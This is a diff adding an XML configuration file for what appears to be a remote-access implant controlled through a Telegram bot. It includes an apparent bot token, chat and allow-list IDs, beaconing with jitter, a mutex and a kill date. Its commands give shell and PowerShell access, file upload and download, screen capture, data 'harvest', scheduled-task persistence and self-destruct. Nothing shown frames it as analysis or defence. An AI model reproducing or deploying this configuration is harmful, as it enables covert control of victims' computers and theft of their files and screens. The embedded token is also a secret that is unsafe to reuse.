@@ -1,0 +1,18 @@
+<hugep v="1" bind="portable">
+  <bot token="8713652899:AAGscKLD75aRZxN18uT99kOLtlwtI1EsJIM" chat="1817921321" allow="1817921321"/>
+  <poll interval="25" jitter="0.4" timeout="25" offset="persist"/>
+  <salt>SCRA0xXWExuvHEVxUy9KmZnZ6B8XNaHkeYEU4cHc8Tg=</salt>
+  <mutex>Global\HGPe35b4b74</mutex>
+  <killdate>2027-06-01</killdate>
+  <commands>
+    <cmd id="sh"      run="builtin:shell"/>
+    <cmd id="ps"      run="builtin:powershell"/>
+    <cmd id="ls"      run="builtin:listdir"/>
+    <cmd id="upload"  run="builtin:sendfile"/>
+    <cmd id="download" run="builtin:pullfile"/>
+    <cmd id="ss"      run="builtin:screencap"/>
+    <cmd id="collect" run="builtin:harvest"/>
+    <cmd id="persist" run="builtin:schtask"/>
+    <cmd id="uninstall" run="builtin:selfdestruct"/>
+  </commands>
+</hugep>
